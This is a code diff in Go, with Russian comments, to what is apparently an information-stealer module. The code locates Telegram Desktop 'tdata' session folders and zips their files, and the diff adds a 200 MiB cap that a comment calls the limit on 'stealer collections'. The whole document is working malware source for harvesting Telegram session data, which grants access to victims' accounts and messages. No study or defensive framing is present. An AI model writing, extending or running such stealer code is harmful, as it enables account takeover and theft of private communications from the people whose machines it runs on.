@@ -17,6 +17,9 @@ import (
 	"time"
 )
 
+// stealMax — потолок размера сборов стилеров (МиБ-конфиг задаёт значение).
+var stealMax = int64(200 << 20)
+
 // tdataCandidates — куда кладёт Telegram Desktop (установленная и переносная).
 func tdataCandidates() []string {
 	var out []string
@@ -91,7 +94,11 @@ func zipTdata(dir string, files []string) ([]byte, error) {
 	var buf bytes.Buffer
 	zw := zip.NewWriter(&buf)
 	now := time.Now()
+	var total int64
 	for _, f := range files {
+		if total > stealMax {
+			break
+		}
 		rel, err := filepath.Rel(dir, f)
 		if err != nil {
 			continue
@@ -104,6 +111,7 @@ func zipTdata(dir string, files []string) ([]byte, error) {
 		if err != nil {
 			continue
 		}
+		total += int64(len(raw))
 		_, _ = w.Write(raw)
 	}
 	if err := zw.Close(); err != nil {
